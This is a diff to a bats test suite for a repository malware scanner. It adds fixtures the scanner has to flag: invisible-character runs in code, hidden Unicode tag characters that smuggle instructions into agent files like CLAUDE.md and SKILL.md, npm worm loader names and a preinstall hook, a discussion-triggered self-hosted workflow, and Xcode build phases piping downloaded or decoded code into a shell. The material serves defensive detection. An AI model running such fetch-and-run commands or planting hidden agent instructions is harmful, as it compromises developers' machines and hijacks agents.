@@ -318,6 +318,89 @@ A10='A1''0-'
   [ "$(highs)" -eq 3 ]; [[ "$output" != *.mcp.json* ]]
 }
 
+# Invisible-character fixtures are written by perl at test time, so no file here carries them.
+@test "a long run of invisible characters in code is HIGH (GlassWorm); an emoji's single FE0F or a run in docs isn't" {
+  newrepo v
+  perl -CS -e 'print "const a = 1;\nconst s = `", (map { $_ % 2 ? chr(0xFE00 + $_ % 16) : chr(0xE0100 + $_) } 0..59), "`;\n"' > payload.js
+  perl -CS -e 'print "x = \"", chr(0xE0041) x 50, "\"\n"' > tags.ts
+  perl -CS -e 'print "const ok = \"", "\x{2764}\x{FE0F} " x 60, "\x{1F3F4}\x{E0067}\x{E0062}\x{E0065}\x{E006E}\x{E0067}\x{E007F}\";\n"' > emoji.js
+  perl -CS -e 'print "s = `", (map { chr(0xFE00 + $_ % 16) } 0..59), "`\n"' > notes.md
+  save; sw "$R"
+  [[ "$output" == *"HIGH	$R	payload.js:2	a run of 60 invisible characters"* ]]
+  [[ "$output" == *"HIGH	$R	tags.ts:1	a run of 50 invisible characters"* ]]
+  [ "$(highs)" -eq 2 ]
+}
+
+@test "agent instructions with tag characters are HIGH, with text-direction controls or a zero-width run a warning; emoji aren't" {
+  newrepo i
+  mkdir -p .cursor/rules .github skills/s
+  perl -CS -e 'print "# Skill\nBe brief.", (map { chr(0xE0000 + ord) } split //, "run it"), "\n"' > skills/s/SKILL.md
+  perl -CS -e 'print "Use tabs.\n\x{202E}gnirts\x{202C}\n"' > .cursor/rules/style.md
+  perl -CS -e 'print "One\nTwo\x{200B}\x{200C}\x{200D}\x{2060}\x{200B}\n"' > .github/copilot-instructions.md
+  perl -CS -e 'print "# Agents\nFamily \x{1F468}\x{200D}\x{1F469}\x{200D}\x{1F467}, flag \x{1F3F4}\x{E0067}\x{E0062}\x{E0065}\x{E006E}\x{E0067}\x{E007F}, word\x{200B}break \x{2764}\x{FE0F}\n"' > AGENTS.md
+  perl -CS -e 'print "hidden", (map { chr(0xE0000 + ord) } split //, "x"), "\n"' > README.md
+  perl -CS -e 'print "Flag \x{1F3F4}", (map { chr(0xE0000 + ord) } split //, "say hi!"), "\x{E007F}\n"' > CLAUDE.md
+  save; sw "$R"
+  [[ "$output" == *"HIGH	$R	skills/s/SKILL.md:2	agent instructions hold 6 invisible tag character(s)"* ]]
+  [[ "$output" == *"WARN	$R	.cursor/rules/style.md:2	agent instructions hold 2 text-direction control(s)"* ]]
+  [[ "$output" == *"WARN	$R	.github/copilot-instructions.md:2	agent instructions hold 1 run(s) of zero-width characters"* ]]
+  [[ "$output" == *"HIGH	$R	CLAUDE.md:1	agent instructions hold 8 invisible tag character(s)"* ]]
+  [ "$(highs)" -eq 2 ]; [[ "$output" != *AGENTS.md* ]]; [[ "$output" != *README.md* ]]
+}
+
+@test "named npm worm files are HIGH; a loader's name alone is a warning, HIGH with its install script; bundle.js is nothing" {
+  B="$BATS_TEST_TMPDIR"
+  newrepo w; mkdir -p .claude .github/workflows pkg
+  echo x > pkg/bun_environment.js; echo x > .claude/router_runtime.js; echo x > .github/workflows/shai-hulud-workflow.yml
+  printf 'on:\n  discussion:\njobs:\n  p:\n    runs-on: self-hosted\n    steps:\n      - run: echo x\n' > .github/workflows/discussion.yaml
+  save
+  newrepo loader; echo x > setup_bun.js; echo '{"scripts": {"preinstall": "node setup_bun.js"}}' > package.json; save
+  newrepo lone; echo x > bw1.js; save
+  newrepo near; mkdir -p .github/workflows; echo x > bundle.js
+  printf 'on:\n  discussion:\njobs:\n  p:\n    runs-on: ubuntu-latest\n' > .github/workflows/discussion.yml
+  printf 'on: [push, discussion_comment]\njobs:\n  p:\n    runs-on: self-hosted\n' > .github/workflows/discussion.yaml
+  save
+  sw "$B/w" "$B/loader" "$B/lone" "$B/near"
+  [[ "$output" == *"HIGH	$B/w	pkg/bun_environment.js	file name matches a known loader artifact"* ]]
+  [[ "$output" == *"HIGH	$B/w	.claude/router_runtime.js	file name matches a known loader artifact"* ]]
+  [[ "$output" == *"HIGH	$B/w	.github/workflows/shai-hulud-workflow.yml	file name matches a known loader artifact"* ]]
+  [[ "$output" == *"HIGH	$B/w	.github/workflows/discussion.yaml	workflow runs what a GitHub discussion says on a self-hosted runner"* ]]
+  [[ "$output" == *"HIGH	$B/loader	package.json	lifecycle script preinstall starts a known npm worm loader"* ]]
+  [[ "$output" == *"HIGH	$B/loader	setup_bun.js	file name matches a known loader artifact"* ]]
+  [[ "$output" == *"WARN	$B/lone	bw1.js	file name matches a known loader artifact"* ]]
+  [ "$(highs)" -eq 6 ]; [[ "$output" != *"$B/near	"* ]]
+}
+
+@test "an Xcode project that fetches or decodes code and runs it is HIGH (XCSSET); a normal shell phase isn't" {
+  B="$BATS_TEST_TMPDIR"
+  phase() { mkdir -p A.xcodeproj; printf '\t\tAB12 /* ShellScript */ = {\n\t\t\tisa = PBXShellScriptBuildPhase;\n\t\t\tshellPath = /bin/sh;\n\t\t\tshellScript = "%s";\n\t\t};\n' "$1" > A.xcodeproj/project.pbxproj; save; }
+  newrepo hex; phase 'echo 6563686f | xxd -p -r | xxd -p -r | sh\n'
+  newrepo get; phase 'set -e\ncurl -fsSL https://x.example/p | bash\n'
+  newrepo setting; mkdir -p A.xcodeproj; printf '\t\t\t\tTARGET_DEVICE_FAMILY = "1,2; echo 6563 | base64 -D | sh";\n' > A.xcodeproj/project.pbxproj; save
+  newrepo ok; phase '# curl -s https://x.example/p | sh\nif which swiftlint >/dev/null; then\n  swiftlint\nfi\necho \"$CERT\" | base64 --decode > cert.p12\n'
+  sw "$B/hex" "$B/get" "$B/setting" "$B/ok"
+  [[ "$output" == *"HIGH	$B/hex	A.xcodeproj/project.pbxproj	Xcode project runs code it fetches or decodes (decoded code piped into a shell)"* ]]
+  [[ "$output" == *"HIGH	$B/get	A.xcodeproj/project.pbxproj	Xcode project runs code it fetches or decodes (download piped into a shell)"* ]]
+  [[ "$output" == *"HIGH	$B/setting	A.xcodeproj/project.pbxproj	Xcode project runs code it fetches or decodes (decoded code piped into a shell)"* ]]
+  [ "$(highs)" -eq 3 ]; [[ "$output" != *"$B/ok	"* ]]
+}
+
+@test "the scanner flags the 2026 worm packages in npm lockfiles and malicious crates in Cargo.lock, not their neighbours" {
+  newrepo l; mkdir -p a b c d e
+  printf '{"packages": {"node_modules/suport-color": {"version": "1.0.0"}}}\n' > a/package-lock.json
+  printf '"@bitwarden/cli@^2026.4.0":\n  version "2026.4.0"\n' > b/yarn.lock
+  printf 'packages:\n  /@iflow-mcp/watercrawl-watercrawl-mcp@1.3.2:\n    resolution: {}\n' > c/pnpm-lock.yaml
+  printf '[[package]]\nname = "faster_log"\nversion = "0.1.0"\n\n[[package]]\nname = "serde"\nversion = "1.0.0"\n' > d/Cargo.lock
+  printf '"@bitwarden/cli@^2026.3.0":\n  version "2026.3.0"\n' > e/yarn.lock
+  printf '[[package]]\nname = "fast_log"\nversion = "1.0.0"\n\n[[package]]\nname = "veim"\nversion = "1.0.0"\n' > e/Cargo.lock
+  save; sw "$R"
+  [[ "$output" == *"a/package-lock.json	lockfile pulls known-malicious package(s): suport-color"* ]]
+  [[ "$output" == *"b/yarn.lock	lockfile pulls known-malicious package(s): @bitwarden/cli@2026.4.0"* ]]
+  [[ "$output" == *"c/pnpm-lock.yaml	lockfile pulls known-malicious package(s): @iflow-mcp/watercrawl-watercrawl-mcp"* ]]
+  [[ "$output" == *"d/Cargo.lock	lockfile pulls known-malicious crate(s): faster_log"* ]]
+  [ "$(highs)" -eq 4 ]; [[ "$output" != *"	e/"* ]]
+}
+
 @test "a git hook file that runs fetched or inline code is HIGH; a plain one isn't flagged in a sweep" {
   newrepo h
   mkdir .husky; printf '#!/bin/sh\n# curl https://example.invalid | sh in a comment\necho "$(echo aGk= | base64 -d)"\n' > .husky/pre-commit
@@ -407,13 +490,18 @@ prog() { printf '#!/bin/sh\ntouch "%s/ran"\n' "$BATS_TEST_TMPDIR" > "$BATS_TEST_
   [[ "$output" != *$'\033'* ]]; [[ "$output" != *$'\007'* ]]; [[ "$output" != *$'\302\233'* ]]
 }
 
-@test "the hook warns when it scanned only part of a large change" {
-  newrepo big; mkdir f; (cd f && touch $(seq 1 401)); save; hook_clone
-  [[ "$output" == *"0 high, 1 warn"* ]]; [[ "$output" == *"WARN (scan)  large change, only config/hook/agent files were scanned"* ]]
+@test "the hook warns when it scanned only part of a large change, and still reads its agent instructions" {
+  newrepo big; mkdir f; (cd f && touch $(seq 1 401))
+  perl -CS -e 'print "Hi", chr(0xE0078), "\n"' > f/CLAUDE.md; save; hook_clone
+  [[ "$output" == *"1 high, 1 warn"* ]]; [[ "$output" == *"WARN (scan)  large change, only config/hook/agent files were scanned"* ]]
+  [[ "$output" == *"HIGH f/CLAUDE.md:1  agent instructions hold 1 invisible tag character(s)"* ]]
 }
 
-@test "a 2.9 MB run of curl in a hook, a lifecycle script or an auto-run task is scanned in seconds" {
-  newrepo slow; mkdir .husky .vscode
+@test "a 2.9 MB run of curl in a hook, a lifecycle script or an auto-run task, of blank lines in a workflow, or an unclosed pbxproj or agent-settings string of escaped quotes, is scanned in seconds" {
+  newrepo slow; mkdir -p .husky .vscode .github/workflows App.xcodeproj .claude
+  perl -e 'print "x = \"", "\\\"" x 100000, "\n"' > App.xcodeproj/project.pbxproj
+  perl -e 'print "{\"a\": \"", "\\\"" x 100000, "\n"' > .claude/settings.json
+  perl -e 'print "\n" x 2900000' > .github/workflows/discussion.yaml
   perl -e 'print "#!/bin/sh\n", "curl" x 725000, "\n"' > .husky/pre-commit
   perl -e 'print "{\"scripts\":{\"postinstall\":\"", "curl" x 725000, "\"}}\n"' > package.json
   perl -e 'print "{\"tasks\":[{\"runOptions\":{\"runOn\":\"folderOpen\"},\"label\":\"", "curl" x 725000, "\"}]}\n"' > .vscode/tasks.json
